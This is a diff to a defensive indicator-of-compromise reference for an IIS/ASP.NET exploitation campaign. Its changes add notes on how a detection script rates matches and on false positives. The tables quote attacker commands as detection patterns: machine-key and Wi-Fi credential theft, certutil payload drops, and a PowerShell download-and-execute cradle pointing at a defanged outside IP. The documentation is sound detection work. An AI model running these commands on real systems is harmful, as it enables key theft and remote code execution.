@@ -158,7 +158,7 @@ IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** =
 | `echo NEMESIIS-RCE:<id>-<host>$&whoami`, `echo NMT…`, `ENDNMSS`, `NEMESIIS-END`, `@@<10 hex>:<n>:B@@` | Tool markers | FE, R7 |
 | `findstr /s /i /c:machineKey …\Config\*.config` + `reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s` | Machine key theft | FE, R7 |
 | `appcmd.exe list config /section:system.web/machineKey`, `aspnet_regiis.exe -pd` / `-pdf system.web/machineKey`, `[MachineKeySection]::GetApplicationConfig()`, `AutoGenKeyV4` | Machine key discovery | H |
-| `w3wp.exe` starting `vbc.exe` twice per request (and `vbc.exe` / `csc.exe` starting a shell) | Exploit compiles the injected code; normal apps also compile, so this is a lead only | H, FE, SRA |
+| `w3wp.exe` starting `vbc.exe` twice per request (and `vbc.exe` / `csc.exe` starting a shell) | Exploit compiles the injected code; normal apps also compile, so this is a lead only. The script reports `w3wp.exe` starting `vbc.exe` as Medium and `csc.exe` as Info (every C# site compiles pages, for example right after patching) | H, FE, SRA |
 | `findstr /i "physicalPath" …\applicationHost.config` | Web root lookup | FE |
 | `certutil -decode` / `certutil -urlcache -split -f` | Payload / web shell drop | FE |
 | `(echo\|set /p=<base64>)` repeated | Chunked file upload | FE |
@@ -167,11 +167,16 @@ IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** =
 | `netsh wlan show profiles` | Wi-Fi credential discovery | FE |
 | `IEX ((new-object net.webclient).downloadstring('hxxp://38.33.137[.]165:30858/Wmdrb'))` | Cobalt Strike | R7 |
 
+Harvest-type commands (config reads, secret searches, archiving, uploads, domain discovery, cloud metadata) are
+matched on every command on the host, so routine admin, backup and monitoring commands match them too. The script
+rates them High when `w3wp.exe` started the command and Medium otherwise. Machine-key and credential-dumping
+commands are always High.
+
 ## IIS logs
 
 | Pattern | Context | Source |
 |---|---|---|
-| Unicode quotes and line separators in any form: decoded, `%e2%80%9c` / `%e2%80%9d` / `%ef%bc%82` / `%e2%80%a8` / `%e2%80%a9`, `%u201c`, or replaced by `?` | Exploit requests (IIS may log the decoded or substituted form) | FE, AW |
+| Unicode quotes and line separators in any form: decoded, `%e2%80%9c` / `%e2%80%9d` / `%ef%bc%82` / `%e2%80%a8` / `%e2%80%a9`, `%u201c`, or replaced by `?` | Exploit requests (IIS may log the decoded or substituted form). The script matches them in the URL path, where the exploit puts them; the same characters in a query string alone are ordinary traffic (a search for text pasted from a word processor) and are only one input to `NEM-HTTP-001` | FE, AW |
 | Path starting `/:”,1)` (U+201D), or `/:?,1)` after substitution | Exploit requests | FE, H |
 | Requests for `default.aspx` under `WinSxS` | Public PoC | FE |
 | `...` (three or more dots) path segments; stems of 250+ characters; very long runs of one character | Exploit requests | FE, H |
